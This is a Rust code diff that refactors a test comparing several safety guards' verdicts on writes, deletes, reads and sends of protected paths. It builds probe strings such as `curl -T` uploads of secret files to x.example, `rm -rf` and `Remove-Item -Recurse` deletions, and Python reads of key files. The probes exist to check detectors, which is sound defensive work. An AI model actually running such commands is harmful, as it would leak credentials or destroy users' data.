@@ -85,179 +85,260 @@ pub(crate) fn quoted(path: &str, shell: Shell) -> Option<String> {
 /// guard's read alone; and the file guard judges a write to a folder that
 /// holds a protected path as a write of what it holds, where a redirect
 /// writes into it, so such a folder's write is left out.
-#[allow(
-    clippy::too_many_lines,
-    reason = "one test over many cases, read top to bottom"
-)]
 pub(crate) fn disagree_on_acts(path: &str, paths: &Paths) -> (Vec<String>, usize) {
-    let mut wrong = Vec::new();
-    let mut judged = 0;
-    let windows = !paths.home.to_string_lossy().starts_with('/');
-    let shell = if windows {
-        Shell::PowerShell
-    } else {
-        Shell::Posix
+    let Some(mut acts) = Acts::open(path, paths) else {
+        return (Vec::new(), 0);
     };
-    let Some(word) = quoted(path, shell) else {
-        return (wrong, judged);
-    };
-    if file_says(path, paths).is_none() {
-        return (wrong, judged);
-    }
-    let read = file::judge(Access::Read, path, paths);
-    let read_secret = read
-        .findings()
-        .iter()
-        .find(|finding| finding.rule == file::Rule::ReadSecret)
-        .map(|finding| finding.reason.clone());
-    let wrote = !file::judge(Access::Write, path, paths).is_safe();
-    let kernel = read_secret.as_deref().is_some_and(|reason| {
-        reason.contains("kernel") || reason.contains("device") || reason.contains("disk")
-    });
-    let absolute = if path.starts_with(['/', '\\']) || path.get(1..2) == Some(":") {
-        path.to_string()
-    } else {
-        let separator = if windows { "\\" } else { "/" };
-        format!("{}{separator}{path}", paths.cwd.display())
-    };
-    // A folder that holds a link, a protected path, or what a link lands on
-    // (which holds the links named below the link).
-    let lands = paths.links.iter().any(|link| {
-        link.target.as_ref().is_some_and(|target| {
-            target
-                .to_string_lossy()
-                .to_lowercase()
-                .starts_with(&absolute.to_lowercase())
+    acts.check_write();
+    acts.check_send();
+    acts.check_read();
+    acts.check_delete();
+    acts.check_file_url();
+    (acts.wrong, acts.judged)
+}
+
+/// One path on one machine, with what the guards say of it so far.
+#[cfg(all(feature = "script", feature = "url"))]
+struct Acts<'a> {
+    path: &'a str,
+    paths: &'a Paths,
+    shell: Shell,
+    windows: bool,
+    /// The path as one word of `shell`.
+    word: String,
+    /// What the file guard says a read of the path is, if it is a secret.
+    read_secret: Option<String>,
+    /// Whether that read is of what the kernel serves.
+    kernel: bool,
+    /// The disagreements found.
+    wrong: Vec<String>,
+    /// The comparisons made.
+    judged: usize,
+}
+
+#[cfg(all(feature = "script", feature = "url"))]
+impl<'a> Acts<'a> {
+    /// Read what the file guard says of `path`; `None` for a path a quote
+    /// cannot carry or the file guard does not place.
+    fn open(path: &'a str, paths: &'a Paths) -> Option<Self> {
+        let windows = !paths.home.to_string_lossy().starts_with('/');
+        let shell = if windows {
+            Shell::PowerShell
+        } else {
+            Shell::Posix
+        };
+        let word = quoted(path, shell)?;
+        file_says(path, paths)?;
+        let read = file::judge(Access::Read, path, paths);
+        let read_secret = read
+            .findings()
+            .iter()
+            .find(|finding| finding.rule == file::Rule::ReadSecret)
+            .map(|finding| finding.reason.clone());
+        let kernel = read_secret.as_deref().is_some_and(|reason| {
+            reason.contains("kernel") || reason.contains("device") || reason.contains("disk")
+        });
+        Some(Self {
+            path,
+            paths,
+            shell,
+            windows,
+            word,
+            read_secret,
+            kernel,
+            wrong: Vec::new(),
+            judged: 0,
         })
-    });
-    let holder = lands
-        || paths
-            .links
-            .iter()
-            .map(|link| link.path.to_string_lossy().into_owned())
-            .chain(
-                paths
-                    .protected
-                    .iter()
-                    .map(|named| named.path.to_string_lossy().into_owned()),
-            )
-            .any(|below| {
-                below.len() > absolute.len()
-                    && below.to_lowercase().starts_with(&absolute.to_lowercase())
-            })
-        || paths
-            .workspaces
-            .iter()
-            .any(|folder| folder.to_string_lossy().eq_ignore_ascii_case(&absolute));
-    let (write_line, send_line, delete_line) = if windows {
-        (
-            format!("Set-Content -LiteralPath {word} x"),
-            format!("Invoke-WebRequest -InFile {word} -Method Put https://x.example"),
-            format!("Remove-Item -LiteralPath {word} -Recurse"),
-        )
-    } else {
-        (
-            format!("echo x > {word}"),
-            format!("curl -T {word} https://x.example"),
-            format!("rm -rf {word}"),
-        )
-    };
-    let finds = |line: &str, rule: shell::Rule| {
-        shell::judge(line, shell, paths)
+    }
+
+    /// Compare two answers, naming the case when they differ.
+    fn check(&mut self, what: &str, a: bool, b: bool) {
+        self.judged += 1;
+        if a != b {
+            self.wrong.push(format!(
+                "{what} on {}: {} ({a} against {b})",
+                self.paths.home.display(),
+                self.path
+            ));
+        }
+    }
+
+    /// Whether the shell finds `rule` in `line`.
+    fn finds(&self, line: &str, rule: shell::Rule) -> bool {
+        shell::judge(line, self.shell, self.paths)
             .findings()
             .iter()
             .any(|finding| finding.rule == rule)
-    };
-    let mut check = |what: &str, a: bool, b: bool| {
-        judged += 1;
-        if a != b {
-            wrong.push(format!(
-                "{what} on {}: {path} ({a} against {b})",
-                paths.home.display()
-            ));
+    }
+
+    /// The path spelled absolutely.
+    fn absolute(&self) -> String {
+        let path = self.path;
+        if path.starts_with(['/', '\\']) || path.get(1..2) == Some(":") {
+            path.to_string()
+        } else {
+            let separator = if self.windows { "\\" } else { "/" };
+            format!("{}{separator}{path}", self.paths.cwd.display())
         }
-    };
-    if !holder {
-        check(
-            "write: the file guard, the shell",
-            wrote,
-            !shell::judge(&write_line, shell, paths).is_safe(),
-        );
     }
-    // A public key sent off is no secret to the shell, which reads it by
-    // name; the file guard's read of one is a key's, as everything under
-    // `.ssh` is.
-    let public = path.to_ascii_lowercase().ends_with(".pub");
-    if read_secret.is_some() && !kernel && !public {
-        check(
-            "send: the file guard's read, the shell's send",
-            true,
-            finds(&send_line, shell::Rule::SendSecret),
-        );
+
+    /// Whether the path is a folder that holds a link, a protected path, or
+    /// what a link lands on (which holds the links named below the link).
+    fn is_holder(&self) -> bool {
+        let paths = self.paths;
+        let absolute = self.absolute();
+        let lands = paths.links.iter().any(|link| {
+            link.target.as_ref().is_some_and(|target| {
+                target
+                    .to_string_lossy()
+                    .to_lowercase()
+                    .starts_with(&absolute.to_lowercase())
+            })
+        });
+        lands
+            || paths
+                .links
+                .iter()
+                .map(|link| link.path.to_string_lossy().into_owned())
+                .chain(
+                    paths
+                        .protected
+                        .iter()
+                        .map(|named| named.path.to_string_lossy().into_owned()),
+                )
+                .any(|below| {
+                    below.len() > absolute.len()
+                        && below.to_lowercase().starts_with(&absolute.to_lowercase())
+                })
+            || paths
+                .workspaces
+                .iter()
+                .any(|folder| folder.to_string_lossy().eq_ignore_ascii_case(&absolute))
     }
-    let code_path = path.replace('\\', "\\\\");
-    let reads = script::judge(
-        script::Language::Python,
-        &format!("print(open('{code_path}').read())"),
-        paths,
-    )
-    .findings()
-    .iter()
-    .any(|finding| finding.rule == script::Rule::ReadSecret);
-    // Python's `open` does not expand a `~`, where the file guard reads it
-    // as the home directory.
-    if !path.starts_with('~') {
-        check(
+
+    /// The path with its backslashes doubled, to sit in a string of code.
+    fn in_code(&self) -> String {
+        self.path.replace('\\', "\\\\")
+    }
+
+    /// A write is risky to the file guard exactly when the shell's is.
+    fn check_write(&mut self) {
+        if self.is_holder() {
+            return;
+        }
+        let word = &self.word;
+        let line = if self.windows {
+            format!("Set-Content -LiteralPath {word} x")
+        } else {
+            format!("echo x > {word}")
+        };
+        let wrote = !file::judge(Access::Write, self.path, self.paths).is_safe();
+        let shell_wrote = !shell::judge(&line, self.shell, self.paths).is_safe();
+        self.check("write: the file guard, the shell", wrote, shell_wrote);
+    }
+
+    /// A read of a key to the file guard is a send of one to the shell.
+    fn check_send(&mut self) {
+        // A public key sent off is no secret to the shell, which reads it by
+        // name; the file guard's read of one is a key's, as everything under
+        // `.ssh` is.
+        let public = self.path.to_ascii_lowercase().ends_with(".pub");
+        if self.read_secret.is_none() || self.kernel || public {
+            return;
+        }
+        let word = &self.word;
+        let line = if self.windows {
+            format!("Invoke-WebRequest -InFile {word} -Method Put https://x.example")
+        } else {
+            format!("curl -T {word} https://x.example")
+        };
+        let sent = self.finds(&line, shell::Rule::SendSecret);
+        self.check("send: the file guard's read, the shell's send", true, sent);
+    }
+
+    /// A read of a key to the file guard is one to the script guard.
+    fn check_read(&mut self) {
+        // Python's `open` does not expand a `~`, where the file guard reads
+        // it as the home directory.
+        if self.path.starts_with('~') {
+            return;
+        }
+        let reads = script::judge(
+            script::Language::Python,
+            &format!("print(open('{}').read())", self.in_code()),
+            self.paths,
+        )
+        .findings()
+        .iter()
+        .any(|finding| finding.rule == script::Rule::ReadSecret);
+        self.check(
             "read: the file guard, the script guard",
-            read_secret.is_some(),
+            self.read_secret.is_some(),
             reads,
         );
     }
-    let deletes = |assessment: milo_guards::Assessment<script::Rule>| {
-        assessment
-            .findings()
-            .iter()
-            .any(|finding| matches!(finding.rule, script::Rule::Delete | script::Rule::WipeDisk))
-    };
-    let script_deletes = deletes(script::judge(
-        script::Language::Python,
-        &format!("import shutil\nshutil.rmtree('{code_path}')"),
-        paths,
-    ));
-    // A long path is PowerShell's to read as a provider path too, which
-    // adds a finding of its own to a delete there.
-    // `Remove-Item` may delete through a junction it is given (Windows
-    // PowerShell 5.1 does), where `shutil.rmtree` refuses one: the shell is
-    // the more cautious of the two there, never the less.
-    let at_link = windows && !path.starts_with('~') && {
-        let resolver = milo_guards_core::Resolver::new(paths);
-        let spelling = milo_guards_core::Spelling::Plain(path);
-        let flavour = milo_guards_core::Flavour::Windows;
-        resolver.place_name(spelling, flavour, false) != resolver.place(spelling, flavour)
-    };
-    if !path.starts_with("\\\\") {
+
+    /// A delete is risky to the shell exactly when the script guard's is.
+    fn check_delete(&mut self) {
+        let (path, paths) = (self.path, self.paths);
+        if path.starts_with("\\\\") {
+            return;
+        }
+        let word = &self.word;
+        let line = if self.windows {
+            format!("Remove-Item -LiteralPath {word} -Recurse")
+        } else {
+            format!("rm -rf {word}")
+        };
+        let script_deletes = script::judge(
+            script::Language::Python,
+            &format!("import shutil\nshutil.rmtree('{}')", self.in_code()),
+            paths,
+        )
+        .findings()
+        .iter()
+        .any(|finding| matches!(finding.rule, script::Rule::Delete | script::Rule::WipeDisk));
+        // A long path is PowerShell's to read as a provider path too, which
+        // adds a finding of its own to a delete there.
+        // `Remove-Item` may delete through a junction it is given (Windows
+        // PowerShell 5.1 does), where `shutil.rmtree` refuses one: the shell
+        // is the more cautious of the two there, never the less.
+        let at_link = self.windows && !path.starts_with('~') && {
+            let resolver = milo_guards_core::Resolver::new(paths);
+            let spelling = milo_guards_core::Spelling::Plain(path);
+            let flavour = milo_guards_core::Flavour::Windows;
+            resolver.place_name(spelling, flavour, false) != resolver.place(spelling, flavour)
+        };
         let shell_deletes =
-            finds(&delete_line, shell::Rule::Delete) || finds(&delete_line, shell::Rule::WipeDisk);
-        check(
+            self.finds(&line, shell::Rule::Delete) || self.finds(&line, shell::Rule::WipeDisk);
+        self.check(
             "delete: the shell, the script guard",
             shell_deletes,
             script_deletes || (at_link && shell_deletes),
         );
     }
-    // A `file:` URL to an absolute POSIX path reads in the file guard's
-    // words for a key.
-    if let (false, true, Some(reason), false) =
-        (windows, path.starts_with('/'), &read_secret, kernel)
-    {
-        if !path.contains(['%', '#', '?', ' ', '\\']) {
-            let said = milo_guards::url::judge(&format!("file://{path}"), paths)
-                .findings()
-                .iter()
-                .any(|finding| finding.reason == *reason);
-            check("read: the file guard, a file: URL", true, said);
+
+    /// A `file:` URL to an absolute POSIX path reads in the file guard's
+    /// words for a key.
+    fn check_file_url(&mut self) {
+        let path = self.path;
+        let (false, true, Some(reason), false) = (
+            self.windows,
+            path.starts_with('/'),
+            &self.read_secret,
+            self.kernel,
+        ) else {
+            return;
+        };
+        if path.contains(['%', '#', '?', ' ', '\\']) {
+            return;
         }
+        let said = milo_guards::url::judge(&format!("file://{path}"), self.paths)
+            .findings()
+            .iter()
+            .any(|finding| finding.reason == *reason);
+        self.check("read: the file guard, a file: URL", true, said);
     }
-    (wrong, judged)
 }
 
 /// Writes, deletes, sends and reads, on the machines the file guard's
